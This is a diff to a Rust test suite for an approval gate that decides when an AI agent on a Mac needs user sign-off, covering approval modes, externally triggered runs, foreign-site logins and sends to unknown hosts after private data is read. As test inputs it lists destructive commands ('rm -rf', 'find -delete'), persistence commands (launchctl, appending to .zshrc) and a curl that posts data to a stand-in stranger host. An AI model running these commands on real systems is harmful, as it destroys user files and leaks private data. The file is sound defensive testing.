@@ -29,6 +29,15 @@ fn risk(reason: RiskReason, kind: &str, text: &str) -> Risk {
     }
 }
 
+/// The Orbi goes on in another turn of its own (a stored one: an unknown turn counts as outside).
+fn later_turn(app: &App, id: &str) {
+    let turn = app
+        .db
+        .add_message(id, "event", "weiter", None, false, Some("running"))
+        .unwrap();
+    app.pretend_turn(id, turn.id);
+}
+
 /// Whether a card was made: the gate answered nothing and one approval waits.
 async fn card_for(app: &Arc<App>, id: &str, risk: &Risk) -> bool {
     let before = app.db.pending_approvals(Some(id)).len();
@@ -155,10 +164,23 @@ async fn an_ask_first_rule_wins_in_every_mode_and_skips_the_reviewer() {
 }
 
 #[tokio::test]
-async fn a_foreign_login_and_1password_pass_in_all_but_ask_in_ask() {
-    for kind in ["login", "1password:Bank", "mac_ui:x"] {
-        for (mode, card) in [(ApprovalMode::All, false), (ApprovalMode::Ask, true)] {
+async fn a_login_on_a_foreign_website_asks_in_every_mode_and_on_its_own_only_in_ask() {
+    // The kind, and whether "Auto" (with a reviewer that allows) and "Alles erlauben" make a card.
+    for (kind, auto, all) in [
+        // The vault's login on a website it is not saved for.
+        ("login", true, true),
+        // 1Password: on a website the entry does not name, and on its own.
+        ("login_foreign:1password:Bank", true, true),
+        ("1password:Bank", false, false),
+        ("mac_ui:x", false, false),
+    ] {
+        for (mode, card) in [
+            (ApprovalMode::Ask, true),
+            (ApprovalMode::Auto, auto),
+            (ApprovalMode::All, all),
+        ] {
             let app = test_app();
+            fake::set(&app, FakeReviewer::allow());
             let id = orbi(&app, mode);
             let action = risk(RiskReason::Credentials, kind, "Login");
             assert_eq!(card_for(&app, &id, &action).await, card, "{mode:?} {kind}");
@@ -236,7 +258,7 @@ async fn the_same_action_in_the_same_turn_is_reviewed_once() {
     assert_eq!(reviewer.calls(), 1);
     assert!(app.mode_allows(&id, &two).await);
     assert_eq!(reviewer.calls(), 2);
-    app.pretend_turn(&id, 7);
+    later_turn(&app, &id);
     assert!(app.mode_allows(&id, &one).await);
     assert_eq!(reviewer.calls(), 3, "a new turn asks again");
 }
@@ -253,7 +275,7 @@ async fn a_denied_action_is_not_reviewed_again_until_the_user_writes() {
     app.db.decide_approval(card, "denied").unwrap();
     let eager = FakeReviewer::allow();
     fake::set(&app, eager.clone());
-    app.pretend_turn(&id, 7);
+    later_turn(&app, &id);
     assert!(!app.mode_allows(&id, &action).await);
     assert_eq!(eager.calls(), 0);
     std::thread::sleep(Duration::from_millis(3));
@@ -596,6 +618,8 @@ async fn the_reviewers_time_comes_out_of_the_wait_for_the_card() {
 async fn what_auto_lets_through_and_what_keeps_its_card() {
     use crate::on_mac::test_jail::mac_app;
     let (mac, dir, _) = mac_app();
+    // Every file that would be replaced is there, and a copy of it can be kept.
+    crate::on_mac::test_jail::keeping_mac(&mac);
     let server = test_app();
     let on_the_mac = [
         ('-', "ls ~/Downloads"),
@@ -622,12 +646,14 @@ async fn what_auto_lets_through_and_what_keeps_its_card() {
             r#"osascript -e 'tell application "Calendar" to get name of calendars'"#,
         ),
         ('r', "osascript /tmp/x.scpt"),
-        ('r', "open /tmp/x.command"),
-        ('r', "launchctl load ~/x.plist"),
-        ('r', "echo x >> ~/.zshrc"),
-        ('r', "tmux send-keys x Enter"),
+        ('c', "open /tmp/x.command"),
+        ('c', "launchctl load ~/x.plist"),
+        ('c', "echo x >> ~/.zshrc"),
+        ('c', "tmux send-keys x Enter"),
         ('-', "curl -d status=ok https://api.example.com/notify"),
         ('c', "find ~/Documents/alt -delete"),
+        // What cannot be kept aside keeps its card.
+        ('c', "unzip -o a.zip -d ~/Documents"),
         (
             'c',
             "echo neu > ~/Documents/liste.txt; rm -rf ~/Documents/alt",
@@ -716,4 +742,100 @@ fn an_approval_names_the_chat_that_shows_it() {
         (a["chatType"].as_str(), a["chatId"].as_str()),
         (Some("group"), Some("g1"))
     );
+}
+
+#[tokio::test]
+async fn a_run_from_outside_keeps_more_cards_in_auto_and_in_all() {
+    // (reason, kind, card, reviewer asked) for a run that a mail or a webhook started.
+    for (reason, kind, card, reviewed) in [
+        // What "Auto" lets through unasked is looked at.
+        (RiskReason::System, "mac_run", false, true),
+        (RiskReason::Private, "mac_run", false, true),
+        (RiskReason::System, "mac_app:show:system", true, false),
+        (RiskReason::System, "mac_escape:system", true, false),
+        (RiskReason::Delete, "mac_overwrite:loeschen", true, false),
+        (RiskReason::Message, "approve", true, false),
+        // Final damage keeps its card as in "Auto".
+        (RiskReason::Delete, "mac_run", true, false),
+        (RiskReason::Publish, "mac_run", true, false),
+    ] {
+        for mode in [ApprovalMode::Auto, ApprovalMode::All] {
+            let app = test_app();
+            let reviewer = FakeReviewer::allow();
+            fake::set(&app, reviewer.clone());
+            let id = orbi(&app, mode);
+            later_turn(&app, &id);
+            app.db
+                .conn()
+                .execute("UPDATE messages SET outside = 1 WHERE bot_id = ?1", [&id])
+                .unwrap();
+            let action = risk(reason, kind, "Tun");
+            assert_eq!(card_for(&app, &id, &action).await, card, "{mode:?} {kind}");
+            assert_eq!(reviewer.calls() > 0, reviewed, "{mode:?} {kind}");
+        }
+    }
+}
+
+#[tokio::test]
+async fn after_private_data_was_read_a_stranger_is_looked_at() {
+    let app = test_app();
+    let id = orbi(&app, ApprovalMode::Auto);
+    app.db
+        .add_message(
+            &id,
+            "user",
+            "schick es an wetter.de",
+            None,
+            false,
+            Some("done"),
+        )
+        .unwrap();
+    let send = "curl -d text=hallo https://fremd.example.com/x";
+    let kind = |command: &str| match app.after_private(&id, command, Risk::Free) {
+        Risk::Ask { kind, .. } => Some(kind),
+        Risk::Free => None,
+    };
+    assert_eq!(kind(send), None, "nothing private was read");
+    std::thread::sleep(Duration::from_millis(3));
+    app.note_private(
+        &id,
+        &risk(RiskReason::Private, "mac_run", "liest Nachrichten"),
+    );
+    assert_eq!(kind(send).as_deref(), Some("after_private"));
+    // What the user named, and what stays on this computer.
+    assert_eq!(kind("curl https://wetter.de/heute"), None);
+    assert_eq!(kind("curl http://localhost:8080/x"), None);
+    assert_eq!(kind("ls ~/Downloads"), None);
+    // A new request of the user starts clean.
+    std::thread::sleep(Duration::from_millis(3));
+    app.db
+        .add_message(
+            &id,
+            "user",
+            "und jetzt was anderes",
+            None,
+            false,
+            Some("done"),
+        )
+        .unwrap();
+    assert_eq!(kind(send), None);
+}
+
+#[tokio::test]
+async fn what_nobody_could_read_asks_in_alles_erlauben_too() {
+    use crate::approvals::{Escape, unclear_card, with_escape};
+    let app = test_app();
+    let id = orbi(&app, ApprovalMode::All);
+    let unread = unclear_card("zahl $(x)");
+    for risk in [
+        unread.clone(),
+        with_escape(unread.clone(), Some(Escape::Script), "zahl $(x)"),
+        with_escape(unread.clone(), Some(Escape::Later), "zahl $(x)"),
+        crate::approvals::merge([unread, risk(RiskReason::Delete, "mac_run", "Löschen")]),
+    ] {
+        assert!(card_for(&app, &id, &risk).await, "{risk:?}");
+        let card = app.db.pending_approvals(Some(&id))[0].id;
+        app.db.decide_approval(card, "denied").unwrap();
+        std::thread::sleep(Duration::from_millis(3));
+    }
 }
